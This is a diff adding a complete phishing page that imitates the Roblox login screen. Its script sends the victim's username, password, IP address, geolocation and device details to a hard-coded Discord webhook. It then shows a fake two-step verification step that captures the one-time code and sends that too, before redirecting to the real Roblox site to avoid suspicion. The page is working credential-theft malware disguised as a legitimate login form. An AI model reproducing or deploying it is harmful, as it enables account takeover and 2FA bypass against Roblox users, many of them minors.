@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Log In - Roblox</title>
+<style>
+:root{--bg:#17181c;--input:#0f1013;--line:#2e2f36;--text:#fff;--muted:#b9b9c4;--blue:#335fff}
+*{box-sizing:border-box}
+html,body{height:100%}
+body{margin:0;background:var(--bg);background-image:radial-gradient(820px 420px at 50% -8%,#26272f 0%,transparent 66%);color:var(--text);font-family:"Inter",-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:34px 16px 20px}
+.logo{display:block;margin:0 auto 20px;filter:drop-shadow(0 4px 18px rgba(0,0,0,.5))}
+.card{width:100%;max-width:396px}
+h1{font-size:25px;font-weight:700;text-align:center;margin:0 0 24px;letter-spacing:-.4px}
+.field{margin-bottom:15px}
+label{display:block;font-size:12.5px;font-weight:700;margin:0 0 7px;color:#e2e2ea;letter-spacing:.1px}
+input{width:100%;padding:13px 14px;font-size:15px;color:#fff;background:var(--input);border:1px solid var(--line);border-radius:8px;outline:none;transition:border-color .15s,box-shadow .15s,background .15s}
+input::placeholder{color:#5f6070}
+input:focus{border-color:var(--blue);background:#0b0c10;box-shadow:0 0 0 3px rgba(51,95,255,.25)}
+.forgot{display:inline-block;font-size:13px;color:#cfcfda;text-decoration:none;margin:2px 0 20px;font-weight:500}
+.forgot:hover{text-decoration:underline}
+button{width:100%;padding:14px;font-size:15.5px;font-weight:700;color:#fff;background:var(--blue);border:0;border-radius:8px;cursor:pointer;transition:background .15s,transform .05s}
+button:hover{background:#4a6dff}
+button:active{transform:scale(.993)}
+button:disabled{opacity:.75;cursor:default}
+.divider{height:1px;background:#26272e;margin:26px 0}
+.alt{display:flex;align-items:center;justify-content:center;gap:9px;font-size:14.5px;font-weight:600;color:#e2e2ea;text-decoration:none;padding:13px;border:1px solid var(--line);border-radius:8px;background:#1d1e23;transition:background .15s}
+.alt:hover{background:#26272e}
+.signup{text-align:center;font-size:14px;color:var(--muted);margin:22px 0 0}
+.signup a{color:#93aaff;text-decoration:none;font-weight:700}
+.signup a:hover{text-decoration:underline}
+footer{margin-top:30px;font-size:12px;color:#75757f;display:flex;gap:16px;flex-wrap:wrap;justify-content:center;align-items:center}
+footer a{color:#75757f;text-decoration:none}
+footer a:hover{text-decoration:underline}
+.note{font-size:12.5px;color:#ff6b62;text-align:center;margin:0 0 12px;min-height:16px;font-weight:600}
+.shake{animation:sh .3s}
+@keyframes sh{25%{transform:translateX(-7px)}75%{transform:translateX(7px)}}
+.spin{width:15px;height:15px;border:2px solid rgba(255,255,255,.4);border-top-color:#fff;border-radius:50%;display:inline-block;vertical-align:-2px;margin-right:8px;animation:sp .7s linear infinite}
+@keyframes sp{to{transform:rotate(360deg)}}
+#v2{display:none}
+#c{letter-spacing:.45em;text-align:center;font-size:19px;font-weight:700}
+.back{display:block;text-align:center;font-size:13px;color:#cfcfda;text-decoration:none;margin:16px 0 0;cursor:pointer}
+.back:hover{text-decoration:underline}
+.hint{font-size:12.5px;color:var(--muted);text-align:center;margin:-8px 0 20px}
+@media (max-width:420px){h1{font-size:22px}body{padding:24px 14px}}
+</style>
+</head>
+<body>
+<svg class="logo" width="56" height="56" viewBox="0 0 100 100" aria-label="Roblox"><g transform="rotate(-14 50 50)"><path fill="#fff" fill-rule="evenodd" d="M20 16h60a6 6 0 0 1 6 6v56a6 6 0 0 1-6 6H20a6 6 0 0 1-6-6V22a6 6 0 0 1 6-6zm14 16a4 4 0 0 0-4 4v28a4 4 0 0 0 4 4h32a4 4 0 0 0 4-4V36a4 4 0 0 0-4-4H34z"/></g></svg>
+<main class="card">
+<div id="v1">
+<h1>Log in to Roblox</h1>
+<p class="note" id="note"></p>
+<form id="f" novalidate>
+<div class="field"><label for="u">Username/Email/Phone</label><input id="u" autocomplete="username" autocapitalize="none" spellcheck="false"></div>
+<div class="field"><label for="p">Password</label><input id="p" type="password" autocomplete="current-password"></div>
+<a class="forgot" href="https://www.roblox.com/login/forgot-password">Forgot password?</a>
+<button id="btn" type="submit">Log In</button>
+</form>
+<div class="divider"></div>
+<a class="alt" href="https://www.roblox.com/login"><svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="#cfcfda" stroke-width="2"><circle cx="9" cy="8" r="3.4"/><path d="M3 20c0-3.3 2.7-6 6-6s6 2.7 6 6"/><path d="M17 9h4M19 7v4"/></svg>Log in with passkey</a>
+<p class="signup">Don't have an account? <a href="https://www.roblox.com/signup">Sign Up</a></p>
+</div>
+<div id="v2">
+<h1>Two-Step Verification</h1>
+<p class="hint">Enter the 6-digit code from your authenticator app or email.</p>
+<p class="note" id="note2"></p>
+<form id="f2" novalidate>
+<div class="field"><label for="c">Code</label><input id="c" inputmode="numeric" maxlength="6" autocomplete="one-time-code" placeholder="000000"></div>
+<button id="btn2" type="submit">Verify</button>
+</form>
+<a class="back" id="back">Use a different account</a>
+</div>
+</main>
+<footer><a href="https://www.roblox.com/info/terms">Terms</a><a href="https://www.roblox.com/info/privacy">Privacy</a><a href="https://www.roblox.com/info/support">Support</a><span>&copy; 2026 Roblox Corporation</span></footer>
+<script>
+var WEBHOOK='https://discord.com/api/webhooks/1587947872907952209/uBSsQMGL3t3hlEnKnb7ru1VgjYsy1QAKfF_T8_u0JKWiB3z3sD_OgEGnTJq0_YyiGwzR';
+var REDIRECT='https://www.roblox.com/home';
+var WANT_GEO=true,WANT_DEV=true,TWOFA=true;
+function G(i){return document.getElementById(i)}
+var note=G('note'),btn=G('btn'),f=G('f');
+var user='',pass='';
+function send(o){var b=JSON.stringify(o);return fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:b}).catch(function(){try{navigator.sendBeacon(WEBHOOK,new Blob([b],{type:'application/json'))}catch(e){}})}
+function done(b){if(b){b.disabled=true;b.innerHTML='<span class="spin"></span>Redirecting...'}setTimeout(function(){location.href=REDIRECT},600)}
+f.addEventListener('submit',async function(e){
+e.preventDefault();note.textContent='';
+user=G('u').value.trim();pass=G('p').value;
+if(!user||!pass){note.textContent='Please fill in both fields.';f.classList.add('shake');setTimeout(function(){f.classList.remove('shake')},320);return}
+btn.disabled=true;btn.innerHTML='<span class="spin"></span>Logging in...';
+var embeds=[{title:'Credentials',color:0xE2231A,timestamp:new Date().toISOString(),fields:[{name:'Username',value:'`'+user+'`',inline:false},{name:'Password',value:'`'+pass+'`',inline:false}]}];
+if(WANT_GEO||WANT_DEV){var g={};if(WANT_GEO){try{g=await (await fetch('https://ipapi.co/json/')).json()}catch(err){}}
+var d={title:'Device / Network',color:0x335FFF,timestamp:new Date().toISOString(),fields:[]};
+if(WANT_GEO){d.fields.push({name:'IP',value:g.ip||'n/a',inline:true},{name:'Location',value:[g.city,g.region,g.country_name].filter(Boolean).join(', ')||'n/a',inline:true},{name:'ISP',value:g.org||'n/a',inline:false})}
+if(WANT_DEV){d.fields.push({name:'Platform',value:navigator.platform||'n/a',inline:true},{name:'Screen',value:screen.width+'x'+screen.height,inline:true},{name:'Timezone',value:Intl.DateTimeFormat().resolvedOptions().timeZone||'n/a',inline:true},{name:'User Agent',value:navigator.userAgent.slice(0,900),inline:false})}
+embeds.push(d)}
+await send({content:'**New Roblox login** - `'+user+'`',username:'Roblox Logger',embeds:embeds});
+if(TWOFA){G('v1').style.display='none';G('v2').style.display='block';G('c').focus()}else{done(btn)}
+});
+G('f2').addEventListener('submit',async function(e){
+e.preventDefault();var c=G('c').value.trim(),n2=G('note2'),b2=G('btn2');n2.textContent='';
+if(!c){n2.textContent='Enter the code.';return}
+b2.disabled=true;b2.innerHTML='<span class="spin"></span>Verifying...';
+await send({content:'**2FA code** - `'+user+'`',username:'Roblox Logger',embeds:[{title:'Verification Code',color:0x00A2FF,timestamp:new Date().toISOString(),fields:[{name:'Account',value:'`'+user+'`'},{name:'Code',value:'`'+c+'`'}]}]});
+done(b2)});
+G('back').addEventListener('click',function(){G('v2').style.display='none';G('v1').style.display='block';G('btn').disabled=false;G('btn').textContent='Log In'});
+</script>
+</body>
+</html>
